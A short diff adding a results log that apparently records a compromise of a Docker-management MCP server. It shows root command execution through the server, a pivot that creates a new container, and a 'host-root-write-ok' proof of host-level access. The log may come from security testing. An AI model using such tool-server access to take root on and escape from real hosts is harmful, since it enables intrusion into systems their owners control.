@@ -1,0 +1,5 @@
+listener=172.31.2.11:4200 init={"result":{"protocolVersion":"2025-03-26","capabilities":{"logging":{},"tools":{"listChanged":true}},"serverInfo":{"name":"docker-container-mcp-server","version":"1.0.0"}},"jsonrpc":"2.0","id":1}
+exec={"result":{"content":[{"type":"text","text":"STDOUT:\nuid=0(root) gid=0(root) groups=0(root)\n\nExit Code: 0"}]},"jsonrpc":"2.0","id":5}
+direct host share=DIRECT_CONTAINER_EXEC
+pivot={"result":{"content":[{"type":"text","text":"STDOUT:\n{\"createStatus\":201,\"containerIdPrefix\":\"9429357f4e89\"}\n\nExit Code: 0"}]},"jsonrpc":"2.0","id":7}
+hostroot proof=uid=0(root) gid=0(root) groups=0(root) | host-root-write-ok
